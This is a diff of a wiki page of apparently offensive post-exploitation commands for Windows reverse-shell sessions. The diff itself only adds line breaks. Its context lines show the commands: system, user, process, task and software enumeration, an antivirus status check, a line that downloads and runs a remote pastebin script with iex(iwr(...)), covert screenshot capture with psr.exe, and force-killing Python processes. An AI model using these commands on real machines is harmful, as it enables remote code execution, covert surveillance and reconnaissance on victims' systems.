@@ -22,7 +22,7 @@
 
     systeminfo|findstr "Host OS Type"
 
-<br />
+<br /><br />
 
 |Description|Privileges|Interpreter|
 |---|---|---|
@@ -30,7 +30,7 @@
 
     Get-LocalUser|Select-Object Name,Enabled,Description
 
-<br />
+<br /><br />
 
 |Description|Privileges|Interpreter|
 |---|---|---|
@@ -38,7 +38,7 @@
 
     Get-LocalUser | ft Name,Enabled,LastLogon
 
-<br />
+<br /><br />
 
 |Description|Privileges|Interpreter|
 |---|---|---|
@@ -46,7 +46,7 @@
 
     iex(iwr("https://pastebin.com/raw/L8BVTDV6"))
 
-<br />
+<br /><br />
 
 |Description|Privileges|Interpreter|
 |---|---|---|
@@ -54,7 +54,7 @@
 
     psr.exe /start /output $Env:TMP\SHot.zip /sc 1 /gui 0;Start-Sleep -Seconds 4;psr.exe /stop
 
-<br />
+<br /><br />
 
 |Description|Privileges|Interpreter|
 |---|---|---|
@@ -62,7 +62,7 @@
 
     cmd /c schtasks|findstr "Ready Running"
 
-<br />
+<br /><br />
 
 |Description|Privileges|Interpreter|
 |---|---|---|
@@ -70,7 +70,7 @@
 
     Get-Process|Select-Object Name,Path,Company,Product,StartTime
 
-<br />
+<br /><br />
 
 |Description|Privileges|Interpreter|
 |---|---|---|
@@ -78,7 +78,7 @@
 
     cmd /c tasklist /SVC
 
-<br />
+<br /><br />
 
 |Description|Privileges|Interpreter|
 |---|---|---|
@@ -86,7 +86,7 @@
 
     cmd /c Taskkill /F /IM Python.exe
 
-<br />
+<br /><br />
 
 |Description|Privileges|Interpreter|
 |---|---|---|
@@ -94,13 +94,15 @@
 
     Get-ItemProperty HKLM:\Software\Wow6432Node\Microsoft\Windows\CurrentVersion\Uninstall\* | Select-Object DisplayName, DisplayVersion | Format-Table -AutoSize
 
-<br />
+<br /><br />
 
 |Description|Privileges|Interpreter|
 |---|---|---|
 |Anti-Virus Enumeration|UserLand|powershell|
 
     Get-MpComputerStatus
+
+<br /><br />
 
 **[^] - [Jump to Top](https://github.com/r00t-3xp10it/venom/wiki/CmdLine-&-Scripts-for-reverse-TCP-shell-addicts#octocat-description)**<br />
 <br /><br />
